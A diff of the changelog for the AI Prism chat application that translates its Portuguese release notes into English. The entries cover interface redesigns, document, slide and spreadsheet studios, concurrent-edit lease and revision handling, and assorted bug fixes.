-  primários dessas telas passam a usar a cor de ação (tinta). Sem mudanças de API.
-- **Blocos do chat no novo visual.** Gráficos, tabelas, imagens e insights ganham o mesmo quadro, com título e
-  subtítulo no alto e a exportação em PNG no rodapé. O gráfico passa a ter um seletor de visualização que só
-  oferece os tipos que os próprios dados comportam (barras, linhas, área, pizza, quando há uma série de valores
-  não negativos, e a aba "Tabela" com as mesmas linhas); trocar de tipo e voltar não perde nada. O cartão de
-  apresentação mostra o primeiro slide como miniatura; planilha e documento mostram o ícone do tipo, sem
-  miniatura inventada, e o botão principal de cada cartão e das perguntas do deck passa a ser em tinta. As
-  opções das perguntas de esclarecimento viram chips operáveis pelo teclado (setas para escolha única, Espaço
-  para múltipla), e as respostas continuam salvas no bloco.
-- **Os estúdios de documento e de planilha ganharam o novo layout.** Os dois abrem como painel ao lado do chat
-  (acima de 1100 px), como camada sobre o chat entre 768 e 1100 px e em tela cheia no celular, com o mesmo
-  cabeçalho do estúdio de apresentações: ícone, nome, tipo com a contagem ("Documento · 312 palavras",
-  "Planilha · 3 abas"), Editar e o botão Exportar em tinta. No documento, a barra de formatação agora tem o menu
-  "Estilo do texto" e a página aparece em papel branco nos dois temas, como sairá no .docx. Na planilha, a barra
-  de fórmulas ocupa a largura toda, as abas ficam embaixo com a legenda das cores das células, e as ações de IA
-  (Pedir à IA, Adicionar variação %, Gráfico da seleção e, quando há fórmula, Explicar fórmula) ficam ancoradas ao intervalo selecionado, abrem com as setas do teclado e fecham com Esc, em vez de numa barra
-  fixa; elas enviam o mesmo pedido de ajuste de sempre, com o intervalo selecionado no texto. A planilha continua
-  somente leitura e não há modo de sugestão, versões nem comentários. O botão Compartilhar só aparece quando o
-  estúdio recebe o gesto de compartilhar.
-- **Configurações de administração e do design system no novo visual.** A tabela de modelos agora mostra a marca do
-  provedor em cada linha (no lugar da bolinha colorida), a origem do preço (tabela curada ou negociado) e uma chave
-  «Ativo» por modelo: desligar tira o modelo do seletor de todos, como o antigo botão de remover, e a linha continua na
-  lista para desfazer com um clique. Ferramentas ganha duas listas («Ligadas por padrão» e «Catálogos para escolher em
-  cada conversa»), com os cartões de busca na web, memória e MCP Apps dentro delas. «Administradores» vira «Acesso e
-  políticas»: administradores como etiquetas no campo de adição, e links externos para a documentação de guardrails do AI
-  Gateway e de orçamentos do Databricks. O design system passa a ter um seletor e três abas (Marca, Ativos, Gráficos) sobre
-  os dados que o modelo já carrega: cores, fontes, logo, ícones e as cores das séries dos gráficos. Nenhuma ação foi
-  removida: reordenar, editar, duplicar, publicar para a organização, excluir, importar pasta ou arquivos e baixar o kit
-  continuam disponíveis. Os botões primários dessas telas usam a tinta (`--action`).
-- **A nova interface funciona como um app só, em 1440 e em 390 px.** A tela inicial passa a mostrar o seletor de
-  projeto, o campo de mensagem centralizado e as conversas recentes; a barra do topo mostra o projeto como
-  caminho, o botão do painel de artefatos e "Compartilhar". Compartilhar (no deck e na barra do topo) coloca a
-  conversa em um projeto e abre os membros; uma conversa que já está num projeto vai direto aos membros. Cada
-  projeto tem uma só cor, derivada do id, na tela inicial, na barra lateral e nas telas de projetos. Em larguras
-  de 768 a 1100 px o painel do deck ganha um fundo escurecido que fecha ao clique e com Esc, devolvendo o foco.
-  Em Configurações > Preferências aparecem o modelo e as ferramentas com que uma nova conversa começa e a
-  velocidade da leitura em voz alta. Toda tela tem um único título de página (`h1`), e o teste de acessibilidade
-  cobre também projetos, agentes e custos.
-- **"Compartilhar" também nos estúdios de documento e de planilha.** O botão já aparecia no deck; agora faz a
-  mesma coisa nos três: uma conversa pessoal abre a escolha de projeto e depois os membros, e uma conversa que já
-  está num projeto vai direto aos membros. Se a lista de projetos ainda está carregando, o clique espera por ela
-  em vez de levar à tela de Projetos; se ela falha, aparece um aviso e você continua na conversa.
-- **Guia do usuário e README descrevem a interface da versão 2.0.0.** O guia (`docs/user-guide.md`, com as cópias em
-  pt-BR e es) foi atualizado nas seções que o redesenho mudou: a barra superior (título ou trilha, Compartilhar, selo de
-  custo, painel de artefatos) e a nova seção "Compartilhar uma conversa"; a barra lateral com o gasto do mês, os pontos de
-  cor dos projetos, o tema e o trilho; a tela inicial com os três cartões e as conversas recentes; os seletores de modelo,
-  ferramentas e estilo de resposta dentro do compositor e os atalhos `/deck`, `/memo`, `/planilha`, `/imagem`, `/genie` e
-  `/python`; o cartão de etapas das respostas; o seletor de visualização do gráfico com a aba Tabela (no lugar de "Ver
+- **Costs page redesigned (admin).** The totals become four cards (total in the period, people, per person and
+  DBUs), computed only from data the page already had: people and the per-person average come from the "Por pessoa"
+  view of the same period, which is now requested once per period, whichever tab is open. The bar chart gives way to
+  share rows (top 10 by cost, with each one's slice), in the pattern of the new look; in the "Por modelo" tab, each row,
+  in the list and in the table, shows the provider mark, inferred from the endpoint name. Period and tabs become
+  segmented controls and primary buttons (such as "Tentar de novo") now use the ink action color, in light and dark
+  themes. The page is still admin-only.
+- **Projects and Agents with the new visual identity.** The project page gains a breadcrumb
+  (Projects / name), a color dot derived from the project, member avatars, the "Compartilhar projeto" button
+  (leads to the members form) and a "Nova conversa neste projeto" bar; conversations stay in the main
+  column and Instructions, Files and Members in the side column. The agent list is now a grid of
+  cards with search, status filters with real counts and a details panel (prompt, model with the
+  provider's brand, tools, schedule, permissions and all actions) that traps focus, closes with Esc and
+  returns focus to the card. The model picker in the agent editor shows the provider's brand. The primary
+  buttons on these screens now use the action color (ink). No API changes.
+- **Chat blocks in the new look.** Charts, tables, images and insights get the same frame, with a title and
+  subtitle at the top and PNG export in the footer. The chart now has a view picker that only
+  offers the types the data itself supports (bars, lines, area, pie, when there is a single series of
+  non-negative values, and the "Tabela" tab with the same rows); switching type and back loses nothing. The
+  presentation card shows the first slide as a thumbnail; spreadsheet and document show the type icon, with no
+  invented thumbnail, and the main button of each card and of the deck questions is now ink. The
+  options of the clarifying questions become chips operable by keyboard (arrows for single choice, Space
+  for multiple), and the answers are still saved in the block.
+- **The document and spreadsheet studios got the new layout.** Both open as a panel beside the chat
+  (above 1100 px), as a layer over the chat between 768 and 1100 px and full screen on mobile, with the same
+  header as the presentations studio: icon, name, type with count ("Documento · 312 palavras",
+  "Planilha · 3 abas"), Edit and the ink Export button. In the document, the formatting bar now has the
+  "Estilo do texto" menu and the page appears on white paper in both themes, as it will come out in the .docx. In the spreadsheet, the formula bar
+  takes the full width, the tabs sit at the bottom with the cell color legend, and the AI actions
+  (Ask AI, Add % variance, Chart from selection and, when there is a formula, Explain formula) are anchored to the selected range, open with the keyboard arrows and close with Esc, instead of living in a fixed
+  bar; they send the same adjustment request as always, with the selected range in the text. The spreadsheet remains
+  read-only and there is no suggestion mode, versions or comments. The Share button only appears when the
+  studio receives the share gesture.
+- **Administration and design system settings in the new look.** The models table now shows the
+  provider's mark on each row (in place of the colored dot), the price source (curated table or negotiated) and an
+  «Ativo» switch per model: turning it off removes the model from everyone's picker, like the old remove button, and the row stays in the
+  list to undo with one click. Tools gets two lists («Ligadas por padrão» and «Catálogos para escolher em
+  cada conversa»), with the web search, memory and MCP Apps cards inside them. «Administradores» becomes «Acesso e
+  políticas»: administrators as tags in the add field, and external links to the AI
+  Gateway guardrails and Databricks budgets documentation. The design system now has a selector and three tabs (Brand, Assets, Charts) over
+  the data the model already loads: colors, fonts, logo, icons and the chart series colors. No action was
+  removed: reordering, editing, duplicating, publishing to the organization, deleting, importing a folder or files and downloading the kit
+  are still available. The primary buttons on these screens use the ink (`--action`).
+- **The new interface works as a single app, at 1440 and at 390 px.** The home screen now shows the project
+  picker, the centered message field and recent conversations; the top bar shows the project as a
+  path, the artifact panel button and "Compartilhar". Sharing (in the deck and in the top bar) puts the
+  conversation in a project and opens the members; a conversation that is already in a project goes straight to the members. Each
+  project has a single color, derived from the id, on the home screen, in the sidebar and on the projects screens. At widths
+  of 768 to 1100 px the deck panel gets a dimmed backdrop that closes on click and with Esc, returning focus.
+  In Settings > Preferences the model and tools a new conversation starts with and the
+  read-aloud speed appear. Every screen has a single page title (`h1`), and the accessibility test
+  also covers projects, agents and costs.
+- **"Compartilhar" also in the document and spreadsheet studios.** The button already appeared in the deck; now it does the
+  same thing in all three: a personal conversation opens the project choice and then the members, and a conversation that is
+  already in a project goes straight to the members. If the project list is still loading, the click waits for it
+  instead of leading to the Projects screen; if it fails, a notice appears and you stay in the conversation.
+- **The user guide and README describe the version 2.0.0 interface.** The guide (`docs/user-guide.md`, with the pt-BR and
+  es copies) was updated in the sections the redesign changed: the top bar (title or breadcrumb, Share, cost
+  badge, artifacts panel) and the new section "Compartilhar uma conversa"; the sidebar with the month's spend, the project
+  color dots, the theme and the rail; the home screen with the three cards and recent conversations; the model,
+  tools and response style pickers inside the composer and the `/deck`, `/memo`, `/planilha`, `/imagem`, `/genie` and
+  `/python` shortcuts; the steps card of responses; the chart view selector with the Table tab (replacing "Ver
   dados"); os cartões de artefato; o painel dos estúdios, as ações rápidas na seleção do deck, as ações de IA e "Explicar
-  fórmula" na planilha e o Compartilhar nos três estúdios; os padrões para novas conversas e a velocidade da leitura em voz
-  alta; a tabela de modelos com as marcas dos provedores, as abas Marca, Ativos e Gráficos do design system e a página
-  Acesso e políticas; e a cor dos projetos. Os seletores do cabeçalho, que não existem mais, saíram do texto.
-- **Capturas de tela no README.** Os três README (`README.md`, `README.pt-BR.md`, `README.es.md`) ganham a seção
-  "Screenshots" com imagens em `docs/screenshots/` (início, conversa em tema claro e escuro, Estúdio de Slides, Estúdio de
-  Planilhas e dois quadros de 390 px), geradas contra o servidor de fixtures, sem dados reais. Os trechos do README sobre o
-  taxímetro e os passos de ferramenta seguem a nova interface.
-- **Custos (organização)**: o detalhamento por recurso, modelo, pessoa ou tag agora aparece logo abaixo dos cartões de resumo, já na primeira tela. O bloco de custo da busca na web, visível só para administradores, passou para depois do detalhamento.
-- **Editor de slides: painel Design no nível do slide e foco visível na prévia.** Com nenhum elemento selecionado, o painel
-  Design agora mostra a seção "Slide N": fundo com as cores do design system ativo, margens do slide (superior, direita,
-  inferior, esquerda) e uma grade (colunas e espaçamento) que é só uma guia do editor, desligada por padrão, e nunca é
-  salva nem exportada. Fundo e margens passam pela mesma operação de edição dos elementos, então desfazer/refazer,
-  Salvar/Descartar e a exportação .pptx os levam junto. A prévia do slide, que é uma parada do teclado, passa a mostrar o
-  anel de foco padrão do aplicativo.
-- **Salvar à mão com outra edição em andamento é recusado: `409 deck_busy` / `spreadsheet_busy` / `document_busy`**
-  com `{ phase, retryAfterMs }` e sem conteúdo (antes sobrescrevia em silêncio e roubava a concessão). A prévia do ajuste
-  por IA também segura a concessão agora, então uma segunda prévia ou um salvamento de outra aba esperam.
-- **O banco recusa (`55006`) toda escrita de conteúdo sob concessão alheia, sem exceção** (migração 0038): a saída
-  provisória da V1 (`app.lease_gate`, `markLegacyWrite`) foi removida. O titular continua passando por `app.artifact_claim`.
-- `busyBody` aceita a língua e devolve a mensagem de `<tipo>_busy` também em en e es (pt continua o padrão).
-- Os avisos de boa notícia dos estúdios («v5 salva») usam o aviso informativo do shell; `pushToast` dos estúdios continua sendo o de erro.
-- As gravações de versão enviam `If-Match` com a revisão do mesmo armazém do autosave e adotam a revisão da resposta, então o próximo autosave depois de restaurar ou salvar não conflita consigo mesmo.
-  Um `428` (cliente sem base) é registrado e nunca repetido; um `409` de conflito abre o diálogo de conflito existente.
-- **O botão de apresentar do editor de slides agora diz "Apresentar" e usa o ícone de apresentação de slides.** Antes
-  era só um triângulo de play sem texto; agora mostra uma tela com play (como o "Apresentação de Slides" do
-  PowerPoint) e o rótulo "Apresentar" / "Present" / "Presentar". A dica explica que abre em tela cheia e que Esc sai.
-- **Abas do diálogo de compartilhamento.** A aba selecionada ganha uma barra de destaque rente ao divisor (sem a
-  curva que aparecia sob o texto), foco visível por teclado e navegação por setas, Home e End (padrão ARIA de
-  abas), só com tokens do tema.
-- **Rodapé da barra lateral: menu da conta e crédito do gateway.** A linha com nome e e-mail no fim da barra
-  lateral agora abre um menu da conta (nome e e-mail completos, sem reticências), com Configurações e dois
-  submenus, Aparência e Idioma da interface, cada um mostrando o valor atual (por exemplo "Sistema (Escuro)").
-  Na barra recolhida, o avatar abre o mesmo menu. O botão de Configurações saiu do cabeçalho e o botão de
-  tema saiu da barra lateral (o tema continua no menu e em Configurações). A barra termina com
-  "Powered by Databricks Unity Gateway" (um ícone com dica na barra recolhida). O menu reserva um espaço vazio
-  para o consumo de budgets; nenhuma API de budget é chamada.
-- Usuários que nunca escolheram um tema seguem o tema padrão definido pelo admin
-  (`prism-theme-manual` marca a escolha explícita).
-- Sem logo de wordmark, a sidebar mostra o ícone da marca em vez do logo do AI Prism.
+  fórmula" in the spreadsheet, and Share in the three studios; the defaults for new conversations and the read-aloud
+  speed; the models table with the provider marks, the Brand, Assets and Charts tabs of the design system and the Access
+  and policies page; and the project color. The header pickers, which no longer exist, were removed from the text.
+- **Screenshots in the README.** The three READMEs (`README.md`, `README.pt-BR.md`, `README.es.md`) gain the
+  "Screenshots" section with images in `docs/screenshots/` (home, conversation in light and dark theme, Slides Studio, Spreadsheet
+  Studio and two 390 px frames), generated against the fixtures server, with no real data. The README passages on the
+  usage ledger and tool steps follow the new interface.
+- **Costs (organization)**: the breakdown by resource, model, person or tag now appears right below the summary cards, on the first screen. The web search cost block, visible only to administrators, moved to after the breakdown.
+- **Slide editor: slide-level Design panel and visible focus on the preview.** With no element selected, the Design
+  panel now shows the "Slide N" section: background with the colors of the active design system, slide margins (top, right,
+  bottom, left) and a grid (columns and spacing) that is only an editor guide, off by default, and is never
+  saved or exported. Background and margins go through the same edit operation as elements, so undo/redo,
+  Save/Discard and the .pptx export carry them along. The slide preview, which is a keyboard stop, now shows the
+  application's standard focus ring.
+- **Saving by hand while another edit is in progress is refused: `409 deck_busy` / `spreadsheet_busy` /
+  `document_busy`** with `{ phase, retryAfterMs }` and no content (before, it silently overwrote and stole the lease).
+  The AI tweak preview now also holds the lease, so a second preview or a save from another tab waits.
+- **The database refuses (`55006`) every content write under someone else's lease, with no exception** (migration
+  0038): the V1 temporary escape hatch (`app.lease_gate`, `markLegacyWrite`) was removed. The holder still goes through
+  `app.artifact_claim`.
+- `busyBody` accepts the language and returns the `<tipo>_busy` message in en and es too (pt remains the default).
+- The good-news notices of the studios («v5 salva») use the shell's informational notice; the studios' `pushToast` remains the error one.
+- Version writes send `If-Match` with the revision from the same store as autosave and adopt the revision from the response, so the next autosave after a restore or save does not conflict with itself.
+  A `428` (client without a base) is logged and never retried; a `409` conflict opens the existing conflict dialog.
+- **The slide editor's present button now says "Apresentar" and uses the slideshow icon.** Before it
+  was just a play triangle with no text; now it shows a screen with a play symbol (like PowerPoint's "Apresentação de Slides")
+  and the label "Apresentar" / "Present" / "Presentar". The tooltip explains that it opens fullscreen and that Esc exits.
+- **Sharing dialog tabs.** The selected tab gets a highlight bar flush with the divider (without the
+  curve that appeared under the text), visible keyboard focus, and navigation by arrows, Home, and End (the ARIA
+  tabs pattern), using theme tokens only.
+- **Sidebar footer: account menu and gateway credit.** The row with name and email at the bottom of the
+  sidebar now opens an account menu (full name and email, no ellipsis), with Settings and two
+  submenus, Appearance and Interface language, each showing the current value (for example "Sistema (Escuro)").
+  In the collapsed sidebar, the avatar opens the same menu. The Settings button left the header and the
+  theme button left the sidebar (the theme remains in the menu and in Settings). The sidebar ends with
+  "Powered by Databricks Unity Gateway" (an icon with a tooltip in the collapsed sidebar). The menu reserves an empty space
+  for budget consumption; no budget API is called.
+- Users who never chose a theme follow the default theme set by the admin
+  (`prism-theme-manual` marks an explicit choice).
+- Without a wordmark logo, the sidebar shows the brand icon instead of the AI Prism logo.
 
 ### Removed
 
@@ -2222,10 +2249,10 @@ into this file, as one dated version section, at release time by
   `/api/admin/budgets*` removida e `/api/usage/summary` não devolve mais `budget`/`display`.
 - Paleta Tailwind sem uso `ink.*` e `lava.600`/`lava.700`. `lava` fica como alias
   obsoleto de `accent` (3 usos em `VoiceOverlay.jsx`).
-- **`DELETE /api/admin/shares/:id`.** A rota transitória (revogar sem motivo) foi removida e responde 404; use
-  `POST /api/admin/shares/:id/revoke` com `reason`.
-- **`ensureSpGrants`**: os GRANTs por requisição, feitos com a identidade de quem chamava, deram
-  lugar ao `migrate.mjs grants`.
+- **`DELETE /api/admin/shares/:id`.** The transitional route (revoke without a reason) was removed and answers 404; use
+  `POST /api/admin/shares/:id/revoke` with `reason`.
+- **`ensureSpGrants`**: the per-request GRANTs, made with the caller's identity, were replaced
+  by `migrate.mjs grants`.
 
 ### Fixed
 
@@ -2239,515 +2266,525 @@ into this file, as one dated version section, at release time by
   ainda é tentada de novo na requisição seguinte.
 - O rótulo da ferramenta Web Fetch referenciava uma função fora de escopo (`truncate`) e
   encerraria o turno com erro assim que a ferramenta fosse reativada (`server/turn.js`).
-- **Lista de anexos da barra lateral com anexos em objeto.** A consulta de `listSessions` lia cada anexo como texto e
-  mostraria o JSON inteiro do manifesto; agora usa o nome do pacote.
-- **Nomes de membros no texto e no manifesto.** O sanitizador de exibição do pacote usa a mesma lista de caracteres
-  inseguros do guard (controles C1, hífen suave, largura zero, bidi e BOM).
-- **Miniaturas: um acerto de cache não contorna mais a lista de versões de um compartilhamento.** As entradas de um
-  compartilhamento `versions` ficam em um escopo próprio, então uma versão que o dono acabou de abrir não é servida a
-  quem só recebeu outras versões. Compartilhamentos ao vivo (incluindo `all_versions`) agora devolvem a versão pedida
-  com `?v=`, não só a cabeça.
-- **Miniaturas: a revisão da cabeça vem da mesma linha do conteúdo.** Se a cabeça muda entre a checagem de acesso e a
-  leitura do conteúdo, o resultado não é guardado como imutável sob a revisão antiga.
-- **Miniaturas: as respostas 204 e 304 também declaram `Content-Type: image/svg+xml`.**
-- **Um gráfico cujo JSON perdeu as últimas chaves não some mais.** Quando a cerca `prism-block` fecha com o objeto ainda
-  aberto por faltarem só `}` ou `]` no final, o app completa os fechamentos e lê o bloco. Valor cortado no meio, texto
-  aberto ou qualquer outra coisa continua sendo descartado como antes. Na avaliação (CH9) isso acontecia em cerca de 2%
-  das respostas do modelo.
-- **Excluir um projeto agora apaga as imagens dos chats dele no volume.** `deleteProject` removia as
-  linhas (CASCADE) e deixava os arquivos órfãos. Na mesma transação ele coleta os `volume_path` de todos os
-  chats do projeto (de todos os membros) e, depois do commit, apaga os arquivos, no máximo 4 por vez; uma
-  falha não derruba a requisição e é contada em um único aviso.
-- **A cor do texto sobre cores do design system agora vem do contraste WCAG real.** `contrastOn` (decks,
-  cabeçalhos de seção das planilhas .xlsx e prévia dos modelos) deixou de usar um limiar de luminância e passa
-  a escolher entre branco e quase preto o que tem a maior razão de contraste, com empate para o escuro. Cores
-  de meio-tom que ficavam com texto branco a 3,6:1 ganham texto escuro acima de 4,5:1. Nenhuma cor do tema
-  muda, só a cor do texto por cima. A cópia local de `contrastOn` em `TemplateSlidePreview` foi removida.
-  Nota em `docs/ui-tokens.md`.
-- **Duas abas no mesmo deck não se sobrescrevem mais em silêncio** (migração `0014_deck_revision`). Cada deck
-  passa a ter uma revisão (`chat_decks.revision`, inteiro, 1 nos decks existentes), devolvida em `GET /api/decks/:id`.
-  `PATCH /api/decks/:id` e `POST /api/decks/:id/tweak` recebem a revisão em que a edição se baseou
-  (cabeçalho `If-Match` ou campo `baseRevision`); o `UPDATE` só casa com essa revisão e a incrementa na mesma
-  instrução. Uma base desatualizada responde `409 deck_conflict` com o deck atual (só do dono ou de membro, como o
-  `GET`) e não grava nada; a edição com IA conflita antes de chamar o modelo. Sem base (uma aba aberta antes do
-  deploy) a escrita é aceita, registrada num aviso `deck_revision_missing`, e também incrementa a revisão. Uma base
-  malformada é `400 deck_revision_invalid`; um deck que não é seu continua `404`, e o `403` de leitura vem antes de
-  qualquer conflito. O número `0013` foi pulado de propósito (reservado por uma tarefa cancelada).
-- **Duas edições com IA simultâneas do mesmo deck gastam o modelo uma vez só.** Antes de chamar o modelo, uma edição
-  que vai gravar toma um lease na linha do deck (`chat_decks.tweak_claim` e `tweak_claim_until`, também na
-  migração `0014`) com um único `UPDATE` condicional à revisão, sem segurar transação durante a chamada. Quem chega
-  com o lease já tomado recebe `409 deck_busy` antes de qualquer gasto, sem conteúdo do deck; quem tem uma base
-  desatualizada continua recebendo `409 deck_conflict`. A gravação final limpa o lease e confere a revisão em que
-  ele foi tomado; toda saída sem gravação (erro do modelo, recusa, gravação perdida para um salvamento) o devolve
-  antes de responder; e ele expira sozinho em 120 s se o processo morrer. A prévia (`preview:true`) não grava e
-  não precisa de lease. O estúdio mostra um aviso localizado e mantém a instrução.
-- **A gravação de uma edição com IA é protegida pelo token do próprio lease.** Se o lease de 120 s vence durante uma
-  chamada lenta ao modelo e outra edição assume o deck, a primeira deixa de gravar (o `UPDATE` exige
-  `tweak_claim` igual ao seu) e responde `409 deck_busy` (ou `409 deck_conflict` se a revisão mudou), sem conteúdo
-  do deck; o claim da sucessora e a gravação dela ficam intactos. Salvamentos normais continuam limpando qualquer lease.
-- **O estúdio de slides mostra o conflito** (en, pt-BR, es): **Recarregar a versão salva** ou **Manter a minha e
-  sobrescrever** (reenvia com a base nova). Enquanto o conflito não é resolvido, o autosave não envia nada
-  (sem laço de 409); **Tentar de novo** traz a pergunta de volta. Planilhas e documentos ficam fora (último
-  salvamento vence, como antes). Guia do usuário atualizado em EN, pt-BR e es.
-- **Quem perde o acesso no meio de uma edição recebe 404, não 500.** Se o criador do deck sai do projeto (ou é
-  removido) enquanto a edição com IA roda, a gravação final é recusada pela RLS (`42501`); `PATCH` e `POST …/tweak`
-  respondem `404 not_found`, sem conteúdo do deck e sem detalhe do banco, e registram um único aviso
-  `deck_access_lost`, sem identidade. Quem perdeu o acesso não consegue devolver o lease; ele expira sozinho em
-  120 s (se o acesso voltar antes, a edição seguinte recebe `409 deck_busy` até a expiração).
-- **Conexões MCP por nome já têm ferramentas no primeiro turno.** Ler `/api/tool-policy` (o cliente faz isso
-  ao carregar) aquece em segundo plano a admissão e a listagem de ferramentas das conexões do usuário, que
-  ficavam frias depois de reiniciar ou de 10 min parado. O aquecimento nunca fica no caminho do turno.
-- **O cache de admissão MCP é por usuário + serviço**, não só por serviço: a classe obtida com o token de um
-  usuário não admite nem recusa o mesmo serviço para outro.
-- **A edição por IA da planilha recusa mais de 4 imagens** (400 com `code` e `limit`, mensagem localizada na
-  tela) em vez de descartar as extras em silêncio.
-- **O estúdio de deck confere o tamanho total da requisição (46 MiB)** antes de enviar: duas notas de 9 MiB
-  ao lado de quatro imagens agora mostram o limite no idioma da interface, e não um 413 genérico.
-- **A prévia dos gráficos da planilha desenha as células com fórmula** com o valor calculado (antes ficavam
-  de fora); uma fórmula que a prévia não sabe calcular continua sendo um vazio, nunca um 0 falso.
-- **Mais de 12 blocos em uma resposta não somem mais em silêncio**: os extras ficam de fora e uma nota no fim
-  da resposta (no idioma escolhido) diz quantos.
-- **As instruções de uma planilha criada no chat são gravadas** junto com o resto do arquivo (se perdiam em
+- **Sidebar attachment list with object attachments.** The `listSessions` query read each attachment as text and
+  would have shown the manifest's entire JSON; it now uses the package name.
+- **Member names in the text and the manifest.** The package's display sanitizer uses the same list of unsafe
+  characters as the guard (C1 controls, soft hyphen, zero width, bidi and BOM).
+- **Thumbnails: a cache hit no longer bypasses a share's version list.** Entries of a
+  `versions` share live in their own scope, so a version the owner just opened is not served to
+  someone who only received other versions. Live shares (including `all_versions`) now return the version requested
+  with `?v=`, not just the head.
+- **Thumbnails: the head revision comes from the same row as the content.** If the head changes between the access check and the
+  content read, the result is not stored as immutable under the old revision.
+- **Thumbnails: the 204 and 304 responses also declare `Content-Type: image/svg+xml`.**
+- **A chart whose JSON lost its last keys no longer disappears.** When the `prism-block` fence closes with the object still
+  open because only `}` or `]` are missing at the end, the app completes the closings and reads the block. A value cut mid-way, open
+  text or anything else is still discarded as before. In the evaluation (CH9) this happened in about 2%
+  of the model's responses.
+- **Deleting a project now deletes its chats' images on the volume.** `deleteProject` removed the
+  rows (CASCADE) and left the files orphaned. In the same transaction it collects the `volume_path` of all the
+  project's chats (of all members) and, after the commit, deletes the files, at most 4 at a time; a
+  failure does not bring down the request and is counted in a single warning.
+- **The text color over design-system colors now comes from the real WCAG contrast.** `contrastOn` (decks,
+  .xlsx spreadsheet section headers, and template preview) no longer uses a luminance threshold and now
+  chooses between white and near-black whichever has the higher contrast ratio, with ties going to dark. Mid-tone colors
+  that got white text at 3.6:1 now get dark text above 4.5:1. No theme color
+  changes, only the text color on top. The local copy of `contrastOn` in `TemplateSlidePreview` was removed.
+  Note in `docs/ui-tokens.md`.
+- **Two tabs on the same deck no longer silently overwrite each other** (migration `0014_deck_revision`). Each deck
+  now has a revision (`chat_decks.revision`, integer, 1 on existing decks), returned by `GET /api/decks/:id`.
+  `PATCH /api/decks/:id` and `POST /api/decks/:id/tweak` receive the revision the edit was based on
+  (`If-Match` header or `baseRevision` field); the `UPDATE` only matches that revision and increments it in the same
+  statement. A stale base answers `409 deck_conflict` with the current deck (only for the owner or a member, like
+  `GET`) and writes nothing; the AI edit conflicts before calling the model. Without a base (a tab opened before the
+  deploy) the write is accepted, logged as a `deck_revision_missing` warning, and also increments the revision. A
+  malformed base is `400 deck_revision_invalid`; a deck that is not yours is still `404`, and the read `403` comes
+  before any conflict. Number `0013` was skipped on purpose (reserved by a cancelled task).
+- **Two simultaneous AI edits of the same deck spend the model only once.** Before calling the model, an edit that
+  is going to write takes a lease on the deck row (`chat_decks.tweak_claim` and `tweak_claim_until`, also in
+  migration `0014`) with a single `UPDATE` conditional on the revision, without holding a transaction during the
+  call. Whoever arrives while the lease is already taken gets `409 deck_busy` before any spend, with no deck
+  content; whoever has a stale base still gets `409 deck_conflict`. The final write clears the lease and checks the
+  revision it was taken at; every exit without a write (model error, refusal, write lost to a save) returns it
+  before responding; and it expires on its own after 120 s if the process dies. The preview (`preview:true`) does
+  not write and does not need a lease. The studio shows a localized notice and keeps the instruction.
+- **The write of an AI edit is protected by the lease's own token.** If the 120 s lease expires during a slow model
+  call and another edit takes over the deck, the first one stops writing (the `UPDATE` requires `tweak_claim` equal
+  to its own) and answers `409 deck_busy` (or `409 deck_conflict` if the revision changed), with no deck content;
+  the successor's claim and write stay intact. Normal saves still clear any lease.
+- **The slides studio shows the conflict** (en, pt-BR, es): **Reload the saved version** or **Keep mine and
+  overwrite** (resends with the new base). While the conflict is unresolved, autosave sends nothing (no 409 loop);
+  **Retry** brings the question back. Spreadsheets and documents are left out (last save wins, as before). User
+  guide updated in EN, pt-BR and es.
+- **Someone who loses access in the middle of an edit gets 404, not 500.** If the deck's creator leaves the project
+  (or is removed) while the AI edit runs, the final write is refused by RLS (`42501`); `PATCH` and `POST …/tweak`
+  answer `404 not_found`, with no deck content and no database detail, and log a single `deck_access_lost` warning,
+  with no identity. Someone who lost access cannot return the lease; it expires on its own after 120 s (if access
+  returns before then, the next edit gets `409 deck_busy` until it expires).
+- **MCP connections by name now have tools on the first turn.** Reading `/api/tool-policy` (the client does this
+  on load) warms up, in the background, the admission and tool listing of the user's connections, which
+  were cold after a restart or 10 min idle. The warm-up is never on the turn's path.
+- **The MCP admission cache is per user + service**, not just per service: the class obtained with one
+  user's token neither admits nor refuses the same service for another user.
+- **AI editing of the spreadsheet refuses more than 4 images** (400 with `code` and `limit`, message localized on
+  screen) instead of silently dropping the extras.
+- **The deck studio checks the total request size (46 MiB)** before sending: two 9 MiB notes
+  next to four images now show the limit in the interface language, not a generic 413.
+- **The spreadsheet chart preview draws formula cells** with the computed value (they used to be
+  left out); a formula the preview cannot compute stays empty, never a false 0.
+- **More than 12 blocks in one reply no longer vanish silently**: the extras are left out and a note at the end
+  of the reply (in the chosen language) says how many.
+- **The instructions of a spreadsheet created in chat are saved** along with the rest of the file (they were lost in
   `commitTurnAnswer`).
-- **A capacidade de deck acompanha a conversa**: o bloco `deck-html` já gravado mantém a capacidade ligada em
-  um pedido de ajuste sem o substantivo "apresentação", e o classificador de intenção pula esses pedidos curtos.
-- **Os chips de ferramenta seguem o idioma da resposta** (pt, en, es), inclusive as ferramentas
-  `create_*`/`update_*`.
-- **Os argumentos das ferramentas de artefato têm teto** (2.000.000 de caracteres serializados): acima disso a
-  chamada falha antes de qualquer geração e o modelo recebe o limite para tentar de novo com menos conteúdo.
-- **`generate_image` só grava a linha da imagem junto com a resposta.** A ferramenta escreve o arquivo, mas a
-  linha em `chat_images` entra na transação do commit da resposta; um turno cancelado ou com erro não deixa
-  linha (e o arquivo é removido).
-- **Salvar um artefato cujo registro já foi varrido pela retenção responde 404**, não 200 (deck, planilha e
-  documento, incluindo a edição por IA que demorou).
-- **As skills nativas aparecem no idioma da interface** (aba Skills e selo do turno), com o texto do servidor
-  como reserva para uma skill que o cliente não conhece.
-- **A tela de projetos lê as conversas de cada projeto uma vez na abertura** (eram duas leituras por projeto).
-- **Os testes de extração de memória não falham mais sem pgvector**: usam a mesma sonda do restante do arquivo
-  e são pulados.
-- **O teste e2e do fluxo de 2.000 tokens conta trabalho** (lotes de escrita no DOM) em vez de medir tarefas de
-  50 ms, que oscilavam no CI.
-- **Tabela de usuários da aba Atividade em telas estreitas.** O e-mail não quebra mais em fragmentos; a tabela rola na horizontal.
-- **Um bloco quebrado não derruba a resposta**: cada bloco da mensagem fica num `BlockErrorBoundary`
-  (W1-6); um gráfico com dados inválidos vira o cartão "não foi possível exibir esta parte" e o texto e
-  os outros blocos continuam.
-- Uma mensagem salva com anexos como objetos (`[{ name, size }]`) não derruba mais o app inteiro
-  (erro React #31): os nomes são extraídos como texto.
-- Rolagem horizontal de blocos de código agora é alcançável pelo teclado (`scrollable-region-focusable`).
-- O botão de quebrar linhas do bloco de código tem área de toque de 44 × 44 px (antes 26 px de largura).
